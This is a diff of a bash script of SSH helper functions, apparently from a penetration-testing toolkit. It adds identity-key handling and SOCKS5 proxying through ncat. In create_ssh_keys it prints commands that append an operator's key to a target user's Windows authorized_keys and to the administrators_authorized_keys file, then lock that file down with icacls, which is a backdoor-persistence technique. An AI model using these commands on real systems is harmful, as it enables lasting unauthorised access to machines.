@@ -1,8 +1,12 @@
 #!/bin/bash
 
 set_ssh_defaults() {
-    if [[ -z "$username" || -z "$password" ]]; then
-        echo "username, password, or ip address is not set."
+    if [[ -z "$username" ]]; then
+        echo "username is not set."
+        return 1
+    fi
+    if [[ -z $password ]] && [[ -z $identity ]]; then
+        echo "Password or identity is not set."
         return 1
     fi
     if [[ -z $ssh_username ]]; then
@@ -78,7 +82,7 @@ run_ssh_identity() {
     set_ssh_defaults || return 1
     local command="$1"
     if [[ -z "$command" ]]; then
-        if pgrep -f "ssh .*$username@$ssh_target" > /dev/null; then
+        if pgrep -f "ssh .*$username$ssh_domain@$ssh_target" > /dev/null; then
             echo "SSH session is already active"
             return 0
         fi
@@ -92,7 +96,7 @@ run_ssh_identity() {
         fi
         ssh_options="-o ProxyCommand=\"ncat --proxy-type socks5 --proxy $proxy_target:$proxy_port  %h %p\" $ssh_options"
     fi
-    local ssh_command="ssh -v -i $identity $ssh_options -o UserKnownHostsFile=/dev/null -o StrictHostKeyChecking=no $username$ssh_domain@$ssh_target -p $ssh_port"
+    local ssh_command="ssh -i $identity $ssh_options -o UserKnownHostsFile=/dev/null -o StrictHostKeyChecking=no $username$ssh_domain@$ssh_target -p $ssh_port"
     echo "$ssh_command"
     if [[ -z "$command" ]]; then
         echo "$ssh_command"
@@ -277,6 +281,9 @@ create_ssh_keys() {
     fi
     generate_linux_download "authorized_keys" "/home/$target_username/.ssh/authorized_keys"
     echo "echo \"$(cat authorized_keys)\" >> /home/$target_username/.ssh/authorized_keys"
+    echo "echo $(cat authorized_keys) >> c:\\users\\$target_username\\.ssh\\authorized_keys"
+    echo "echo $(cat authorized_keys) >> c:\\ProgramData\\ssh\\administrators_authorized_keys"
+    echo 'icacls.exe "C:\ProgramData\ssh\administrators_authorized_keys" /inheritance:r /grant "Administrators:F" /grant "SYSTEM:F"'
 }
 
 remove_openssh_passphrase() {
